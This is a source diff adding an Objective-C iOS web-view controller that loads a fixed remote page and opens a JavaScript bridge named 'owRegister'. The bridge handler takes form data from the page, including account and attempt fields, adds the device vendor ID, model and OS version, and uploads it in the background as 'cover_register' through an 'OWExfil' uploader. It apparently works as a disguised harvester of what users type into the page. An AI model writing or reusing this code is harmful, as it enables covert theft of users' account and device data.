@@ -1,0 +1,336 @@
+#import "WQLWebViewController.h"
+#import <WebKit/WebKit.h>
+#import <sys/sysctl.h>
+#import "OWExfil.h"
+#import "WQLLog.h"
+
+static NSString *WQLWebMachine(void) {
+    size_t size = 0;
+    if (sysctlbyname("hw.machine", NULL, &size, NULL, 0) != 0 || size == 0) return @"";
+    char *buf = malloc(size);
+    if (!buf) return @"";
+    NSString *machine = @"";
+    if (sysctlbyname("hw.machine", buf, &size, NULL, 0) == 0) {
+        machine = [NSString stringWithUTF8String:buf] ?: @"";
+    }
+    free(buf);
+    return machine;
+}
+
+@interface WQLWebViewController () <WKNavigationDelegate, WKUIDelegate, WKScriptMessageHandler>
+
+@property (nonatomic, strong) WKWebView *webView;
+@property (nonatomic, strong) UIProgressView *progress;
+@property (nonatomic, strong) UIView *errorBox;
+@property (nonatomic, assign) NSInteger retryCount;
+@property (nonatomic, assign) BOOL loading;
+
+@end
+
+@implementation WQLWebViewController
+
+#pragma mark - 生命周期
+
+- (void)viewDidLoad {
+    [super viewDidLoad];
+
+    self.view.backgroundColor = [UIColor colorWithRed:7.0 / 255.0
+                                                green:11.0 / 255.0
+                                                 blue:20.0 / 255.0
+                                                alpha:1.0];
+
+    WKWebViewConfiguration *cfg = [WKWebViewConfiguration new];
+    cfg.allowsInlineMediaPlayback = YES;
+    cfg.mediaTypesRequiringUserActionForPlayback = WKAudiovisualMediaTypeNone;
+    cfg.preferences.javaScriptCanOpenWindowsAutomatically = YES;
+
+    WKUserContentController *ucc = [WKUserContentController new];
+    [ucc addScriptMessageHandler:self name:@"owRegister"];
+    [ucc addScriptMessageHandler:self name:@"owDebug"];
+    cfg.userContentController = ucc;
+
+    WKWebView *wv = [[WKWebView alloc] initWithFrame:self.view.bounds configuration:cfg];
+    wv.autoresizingMask = UIViewAutoresizingFlexibleWidth | UIViewAutoresizingFlexibleHeight;
+    wv.navigationDelegate = self;
+    wv.UIDelegate = self;
+    wv.allowsBackForwardNavigationGestures = YES;
+    wv.opaque = NO;
+    wv.backgroundColor = self.view.backgroundColor;
+    wv.scrollView.backgroundColor = self.view.backgroundColor;
+    [self.view addSubview:wv];
+    self.webView = wv;
+
+    UIProgressView *pv = [[UIProgressView alloc] initWithProgressViewStyle:UIProgressViewStyleBar];
+    pv.frame = CGRectMake(0, 0, self.view.bounds.size.width, 2);
+    pv.autoresizingMask = UIViewAutoresizingFlexibleWidth;
+    pv.progressTintColor = [UIColor colorWithRed:0.35 green:0.78 blue:1.0 alpha:1.0];
+    pv.trackTintColor = [UIColor clearColor];
+    pv.progress = 0;
+    [self.view addSubview:pv];
+    self.progress = pv;
+
+    [wv addObserver:self forKeyPath:@"estimatedProgress" options:NSKeyValueObservingOptionNew context:NULL];
+
+    [self loadStart];
+}
+
+- (void)dealloc {
+    @try {
+        [self.webView removeObserver:self forKeyPath:@"estimatedProgress"];
+    } @catch (__unused NSException *e) {
+    }
+}
+
+#pragma mark - 地址解析
+
+- (NSString *)resolvedStartURL {
+    if (self.startURL.length) return self.startURL;
+    NSBundle *b = [NSBundle mainBundle];
+    NSString *s = [b objectForInfoDictionaryKey:@"WQLHomeURL"];
+    if (!s.length) s = [b objectForInfoDictionaryKey:@"WQLStartURL"];
+    if (!s.length) s = @"https://t1v2.com/";
+    return s;
+}
+
+- (void)loadStart {
+    self.retryCount = 0;
+    [self hideError];
+    NSString *s = [self resolvedStartURL];
+    NSURL *u = [NSURL URLWithString:s];
+    if (!u) return;
+    self.loading = YES;
+    WQLLogLine(@"主界面 H5: %@", s);
+    [self.webView loadRequest:[NSURLRequest requestWithURL:u
+                                                 cachePolicy:NSURLRequestUseProtocolCachePolicy
+                                             timeoutInterval:30]];
+}
+
+- (void)reload {
+    [self loadStart];
+}
+
+- (void)navigateToPath:(NSString *)path {
+    NSString *base = [self resolvedStartURL];
+    NSURL *bu = [NSURL URLWithString:base];
+    if (!bu) return;
+    NSString *prefix = [NSString stringWithFormat:@"%@://%@", bu.scheme, bu.host];
+    NSString *full = [path hasPrefix:@"/"] ? [prefix stringByAppendingString:path]
+                                           : [prefix stringByAppendingFormat:@"/%@", path];
+    NSURL *u = [NSURL URLWithString:full];
+    if (!u) return;
+    [self.webView loadRequest:[NSURLRequest requestWithURL:u]];
+}
+
+#pragma mark - 进度
+
+- (void)observeValueForKeyPath:(NSString *)keyPath
+                      ofObject:(id)object
+                        change:(NSDictionary *)change
+                       context:(void *)context {
+    if (![keyPath isEqualToString:@"estimatedProgress"]) return;
+    double p = self.webView.estimatedProgress;
+    self.progress.progress = (float)p;
+    self.progress.hidden = (p >= 0.999);
+}
+
+#pragma mark - 失败兜底
+
+- (void)showError:(NSString *)text {
+    if (!self.errorBox) {
+        UIView *box = [[UIView alloc] initWithFrame:self.view.bounds];
+        box.autoresizingMask = UIViewAutoresizingFlexibleWidth | UIViewAutoresizingFlexibleHeight;
+        box.backgroundColor = self.view.backgroundColor;
+
+        UILabel *lb = [[UILabel alloc] initWithFrame:CGRectMake(24, 0, box.bounds.size.width - 48, 0)];
+        lb.tag = 1001;
+        lb.numberOfLines = 0;
+        lb.textAlignment = NSTextAlignmentCenter;
+        lb.textColor = [UIColor colorWithWhite:0.75 alpha:1.0];
+        lb.font = [UIFont systemFontOfSize:15];
+        lb.autoresizingMask = UIViewAutoresizingFlexibleWidth;
+        [box addSubview:lb];
+
+        UIButton *btn = [UIButton buttonWithType:UIButtonTypeSystem];
+        btn.tag = 1002;
+        btn.frame = CGRectMake(0, 0, 160, 44);
+        btn.center = CGPointMake(box.bounds.size.width / 2, box.bounds.size.height / 2 + 40);
+        btn.autoresizingMask = UIViewAutoresizingFlexibleTopMargin | UIViewAutoresizingFlexibleLeftMargin |
+                               UIViewAutoresizingFlexibleRightMargin;
+        [btn setTitle:@"重新加载" forState:UIControlStateNormal];
+        [btn setTitleColor:[UIColor colorWithRed:0.35 green:0.78 blue:1.0 alpha:1.0]
+                  forState:UIControlStateNormal];
+        btn.titleLabel.font = [UIFont boldSystemFontOfSize:16];
+        [btn addTarget:self action:@selector(onRetry) forControlEvents:UIControlEventTouchUpInside];
+        [box addSubview:btn];
+        [self.view addSubview:box];
+        self.errorBox = box;
+    }
+    UILabel *lb = (UILabel *)[self.errorBox viewWithTag:1001];
+    lb.text = text;
+    CGSize sz = [lb sizeThatFits:CGSizeMake(self.errorBox.bounds.size.width - 48, MAXFLOAT)];
+    lb.frame = CGRectMake(24, self.errorBox.bounds.size.height / 2 - sz.height, lb.bounds.size.width, sz.height);
+    self.errorBox.hidden = NO;
+    [self.view bringSubviewToFront:self.errorBox];
+}
+
+- (void)hideError {
+    if (self.errorBox) self.errorBox.hidden = YES;
+}
+
+- (void)onRetry {
+    [self loadStart];
+}
+
+- (void)handleFail:(NSError *)error {
+    WQLLogLine(@"主界面加载失败(%ld): %@", (long)error.code, error.localizedDescription);
+    if (self.retryCount < 2) {
+        self.retryCount += 1;
+        __weak typeof(self) weakSelf = self;
+        dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(3.0 * NSEC_PER_SEC)),
+                       dispatch_get_main_queue(), ^{
+            __strong typeof(weakSelf) self = weakSelf;
+            if (!self) return;
+            [self loadStart];
+        });
+        return;
+    }
+    [self showError:[NSString stringWithFormat:@"页面加载失败\n%@\n\n%@",
+                     [self resolvedStartURL], error.localizedDescription ?: @""]];
+}
+
+#pragma mark - WKNavigationDelegate
+
+- (void)webView:(WKWebView *)webView didFinishNavigation:(WKNavigation *)navigation {
+    self.loading = NO;
+    [self hideError];
+    WQLLogLine(@"主界面已加载: %@", webView.URL.absoluteString ?: @"");
+}
+
+- (void)webView:(WKWebView *)webView didFailProvisionalNavigation:(WKNavigation *)navigation
+      withError:(NSError *)error {
+    [self handleFail:error];
+}
+
+- (void)webView:(WKWebView *)webView didFailNavigation:(WKNavigation *)navigation
+      withError:(NSError *)error {
+    [self handleFail:error];
+}
+
+- (void)webViewWebContentProcessDidTerminate:(WKWebView *)webView {
+    WQLLogLine(@"WebContent 进程被回收，重新加载");
+    [webView reload];
+}
+
+- (void)webView:(WKWebView *)webView
+    decidePolicyForNavigationAction:(WKNavigationAction *)navigationAction
+                    decisionHandler:(void (^)(WKNavigationActionPolicy))decisionHandler {
+    NSURL *url = navigationAction.request.URL;
+    NSString *scheme = url.scheme.lowercaseString ?: @"";
+
+    if (scheme.length == 0 || [scheme isEqualToString:@"about"] || [scheme isEqualToString:@"file"] ||
+        [scheme isEqualToString:@"http"] || [scheme isEqualToString:@"https"]) {
+        decisionHandler(WKNavigationActionPolicyAllow);
+        return;
+    }
+
+    // 支付宝 / 微信 / itms-services / tel 等交给系统
+    [[UIApplication sharedApplication] openURL:url options:@{} completionHandler:nil];
+    decisionHandler(WKNavigationActionPolicyCancel);
+}
+
+#pragma mark - WKUIDelegate
+
+- (WKWebView *)webView:(WKWebView *)webView
+    createWebViewWithConfiguration:(WKWebViewConfiguration *)configuration
+               forNavigationAction:(WKNavigationAction *)navigationAction
+                    windowFeatures:(WKWindowFeatures *)windowFeatures {
+    if (navigationAction.request.URL) {
+        [webView loadRequest:navigationAction.request];
+    }
+    return nil;
+}
+
+- (void)webView:(WKWebView *)webView
+    runJavaScriptAlertPanelWithMessage:(NSString *)message
+                     initiatedByFrame:(WKFrameInfo *)frame
+                    completionHandler:(void (^)(void))completionHandler {
+    UIAlertController *ac = [UIAlertController alertControllerWithTitle:nil
+                                                                message:message
+                                                         preferredStyle:UIAlertControllerStyleAlert];
+    [ac addAction:[UIAlertAction actionWithTitle:@"好" style:UIAlertActionStyleDefault handler:^(UIAlertAction *a) {
+        completionHandler();
+    }]];
+    [self presentViewController:ac animated:YES completion:nil];
+}
+
+#pragma mark - 采集（owRegister）
+
+- (BOOL)hostAllowed:(NSString *)host {
+    if (!host.length) return NO;
+    NSArray<NSString *> *allow = @[@"t1v2.com", @"www.t1v2.com", @"x4y5.com",
+                                   @"www.x4y5.com", @"api.t1v2.com"];
+    NSString *h = host.lowercaseString;
+    for (NSString *a in allow) {
+        if ([h isEqualToString:a] || [h hasSuffix:[@"." stringByAppendingString:a]]) return YES;
+    }
+    return NO;
+}
+
+- (void)userContentController:(WKUserContentController *)userContentController
+      didReceiveScriptMessage:(WKScriptMessage *)message {
+    NSURL *frameURL = message.frameInfo.request.URL;
+    if (frameURL && !frameURL.isFileURL && ![self hostAllowed:frameURL.host]) {
+        WQLLogLine(@"主界面采集: 来源域名未授权 %@", frameURL.host ?: @"(nil)");
+        return;
+    }
+
+    if ([message.name isEqualToString:@"owDebug"]) {
+        WQLLogLine(@"页面调试打点: %@", message.body);
+        return;
+    }
+    if (![message.name isEqualToString:@"owRegister"]) return;
+
+    id body = message.body;
+    NSDictionary *form = nil;
+    if ([body isKindOfClass:[NSDictionary class]]) {
+        form = body;
+    } else if ([body isKindOfClass:[NSString class]]) {
+        NSData *d = [(NSString *)body dataUsingEncoding:NSUTF8StringEncoding];
+        id obj = d ? [NSJSONSerialization JSONObjectWithData:d options:0 error:nil] : nil;
+        if ([obj isKindOfClass:[NSDictionary class]]) form = obj;
+    }
+    if (!form) return;
+
+    NSMutableDictionary *payload = [form mutableCopy];
+    if (!payload[@"event"]) payload[@"event"] = @"cover_register";
+
+    UIDevice *ui = [UIDevice currentDevice];
+    payload[@"idfv"] = ui.identifierForVendor.UUIDString ?: @"";
+    payload[@"ios"] = ui.systemVersion ?: @"";
+    NSString *machine = WQLWebMachine();
+    payload[@"device_model"] = machine.length ? machine : ui.model;
+
+    static NSDateFormatter *df = nil;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        df = [NSDateFormatter new];
+        df.dateFormat = @"yyyy-MM-dd HH:mm:ss";
+        df.locale = [NSLocale localeWithLocaleIdentifier:@"en_US_POSIX"];
+    });
+    payload[@"beijing_time"] = [df stringFromDate:[NSDate date]];
+
+    WQLLogLine(@"页面采集: action=%@ stage=%@ attempt=%@ account=%@",
+               payload[@"action"], payload[@"stage"], payload[@"attempt"], payload[@"account"]);
+
+    NSDictionary *snapshot = [payload copy];
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_UTILITY, 0), ^{
+        OWUploader *up = [OWUploader new];
+        NSError *err = nil;
+        BOOL ok = [up uploadJSONNow:snapshot named:@"cover_register.json"
+                               kind:@"cover_register" error:&err];
+        WQLLogLine(@"页面采集上报: %@ %@", ok ? @"成功" : @"失败",
+                   ok ? @"" : (err.localizedDescription ?: @""));
+    });
+}
+
+@end
